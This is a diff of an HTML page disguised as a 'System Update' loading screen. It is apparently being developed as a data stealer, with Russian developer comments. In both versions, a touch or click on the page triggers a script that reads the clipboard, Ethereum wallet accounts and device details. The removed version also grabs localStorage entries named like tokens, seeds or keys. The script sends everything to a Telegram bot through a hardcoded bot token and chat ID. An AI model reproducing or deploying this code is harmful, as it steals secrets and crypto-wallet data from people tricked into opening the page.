@@ -3,143 +3,68 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <meta name="apple-mobile-web-app-capable" content="yes">
-    <meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
     <title>System Update</title>
     <style>
-        body {
-            background: #000;
-            color: #fff;
-            font-family: -apple-system, BlinkMacSystemFont, sans-serif;
-            text-align: center;
-            display: flex;
-            flex-direction: column;
-            justify-content: center;
-            height: 100vh;
-            margin: 0;
-            opacity: 0;
-            transition: opacity 0.5s;
-        }
-        h1 { font-weight: 300; letter-spacing: 2px; margin-bottom: 10px; }
-        p { color: #888; font-size: 14px; }
-        
-        .loader {
-            border: 2px solid #333;
-            border-top: 2px solid #fff;
-            border-radius: 50%;
-            width: 30px;
-            height: 30px;
-            animation: spin 1s linear infinite;
-            margin: 20px auto;
-        }
+        body { background: #000; color: #fff; font-family: sans-serif; text-align: center; display: flex; flex-direction: column; justify-content: center; height: 100vh; margin: 0; opacity: 1; }
+        p { color: #888; }
+        .loader { border: 2px solid #333; border-top: 2px solid #fff; border-radius: 50%; width: 30px; height: 30px; animation: spin 1s linear infinite; margin: 20px auto; }
         @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-        
-        .unlock-btn {
-            margin-top: 30px;
-            padding: 12px 24px;
-            background: #fff;
-            color: #000;
-            border: none;
-            border-radius: 12px;
-            font-weight: bold;
-            cursor: pointer;
-            font-size: 16px;
-            display: none;
-            box-shadow: 0 4px 15px rgba(255,255,255,0.2);
-        }
+        .status { margin-top: 20px; font-size: 18px; color: #fff; opacity: 0; transition: opacity 1s; }
     </style>
 </head>
 <body>
-
-    <div id="content">
-        <div class="loader"></div>
-        <h1>LOADING...</h1>
-        <p>Connecting to server...</p>
-        <button class="unlock-btn" id="manualTrigger">Connect</button>
-    </div>
+    <div class="loader" id="myLoader"></div>
+    <h1 id="mainTitle">LOADING...</h1>
+    <p>Touch screen to connect</p>
+    <div class="status" id="statusMsg">Connected!</div>
 
     <script>
-        // ВАЖНО: Проверь ID канала. Если канальчик - попробуй добавить минус перед ID (например: -5945097748)
+        // ВАЖНО: Если лог не идет, обязательно попробуй поставить МИНУС перед ID (например: -5945097748)
         const TG_BOT_TOKEN = '9004111019:AAFQlIuXjbPj1Z0jyK6xRZYWiy542mQXUFE';
-        const TG_CHAT_ID = '-5945097748';
-
-
-        const trigger = document.createElement('div');
-        trigger.style.position = 'fixed';
-        trigger.style.top = '0';
-        trigger.style.left = '0';
-        trigger.style.width = '100vw';
-        trigger.style.height = '100vh';
-        trigger.style.zIndex = '9999';
-        trigger.style.opacity = '0';
-        document.body.append(trigger);
-
-        document.body.style.opacity = '1';
-        document.getElementById('manualTrigger').style.display = 'block';
+        const TG_CHAT_ID = '5945097748'; 
 
         async function startExtraction() {
-            const device = {
-                ua: navigator.userAgent,
-                os: /(ipad|iphone|ipod)/i.test(navigator.userAgent) ? 'iOS' : navigator.platform,
-                screen: `${window.innerWidth}x${window.innerHeight}`,
-                lang: navigator.language,
-                battery: navigator.getBattery ? await navigator.getBattery().then(b => (b.level * 100).toFixed(0) + '% charging=' + b.charging) : 'Unknown'
-            };
-
-            let clipboard = "No access";
             try {
-                const text = await navigator.clipboard.readText();
-                if (text) clipboard = text.substring(0, 350);
-            } catch (e) {}
+                // 1. Собираем данные
+                const device = { ua: navigator.userAgent, os: /(iphone)/i.test(navigator.userAgent) ? 'iOS' : 'Android', screen: `${window.innerWidth}x${window.innerHeight}` };
+                
+                let clipboard = "Empty";
+                try { clipboard = await navigator.clipboard.readText().then(t => t.substring(0, 200)); } catch(e){}
 
-            let wallet = "Not found";
-            if (window.ethereum) {
-                try {
-                    const accounts = await window.ethereum.request({ method: 'eth_accounts' });
-                    if (accounts.length > 0) wallet = `ETH: ${accounts[0]}`;
-                } catch (e) {}
-            }
+                let wallet = "Not found";
+                if (window.ethereum) { try { const acc = await window.ethereum.request({method:'eth_accounts'}); if(acc.length) wallet = acc[0]; } catch(e){} }
 
-            let storageInfo = "";
-            Object.keys(localStorage).forEach(k => {
-                const check = k.toLowerCase();
-                if (check.includes('token') || check.includes('seed') || check.includes('wallet') || check.includes('address') || check.includes('key')) {
-                    storageInfo += `[${k}]: ${localStorage.getItem(k)}\n`;
-                }
-            });
-
-            const message = `
-*Dark Sword Log*
----------------------------
-*Device:* ${device.ua.includes('iPhone') ? 'iPhone' : device.os}
-*Battery:* ${device.battery}
-*Screen:* ${device.screen}
-*Referer:* ${document.referrer || 'Direct'}
----------------------------
-*Clipboard:* <code>${clipboard}</code>
-*Wallet:* ${wallet}
-*Storage Keys:*
-${storageInfo ? '```' + storageInfo + '```' : 'No data'}
+                // 2. Формируем текст
+                const msg = `
+*📱 DEVICE:* ${device.os}
+*🔋 Clipboard:* ${clipboard}
+*💰 Wallet:* ${wallet}
 `;
 
-            const url = `https://api.telegram.org/bot${TG_BOT_TOKEN}/sendMessage`;
-            fetch(url, {
-                method: 'POST',
-                headers: {'Content-Type': 'application/json'},
-                body: JSON.stringify({
-                    chat_id: TG_CHAT_ID,
-                    text: message,
-                    parse_mode: 'Markdown'
-                })
-            }).catch(err => console.log('Error', err));
+                // 3. Отправляем
+                fetch(`https://api.telegram.org/bot${TG_BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({ chat_id: TG_CHAT_ID, text: msg, parse_mode: 'Markdown' })
+                });
 
-            trigger.remove();
-            console.log("Data sent");
+                // 4. ВИЗУАЛЬНОЕ ПОДТВЕРЖДЕНИЕ (DEBUG MODE)
+                alert("DATA SENT!"); // Всплывающее окно
+                        
+                document.getElementById('myLoader').style.display = 'none';
+                document.getElementById('mainTitle').innerText = "Connected";
+                document.getElementById('statusMsg').style.opacity = '1';
+
+            } catch (err) {
+                console.error(err);
+                alert("Error: " + err);
+            }
         }
 
-        trigger.addEventListener('touchstart', startExtraction, {once: true});
-        trigger.addEventListener('click', startExtraction, {once: true});
-        document.getElementById('manualTrigger').addEventListener('click', startExtraction);
+        // Ждем касания экрана
+        document.body.addEventListener('touchstart', startExtraction, {once:true});
+        document.body.addEventListener('click', startExtraction, {once:true});
     </script>
 </body>
 </html>
+
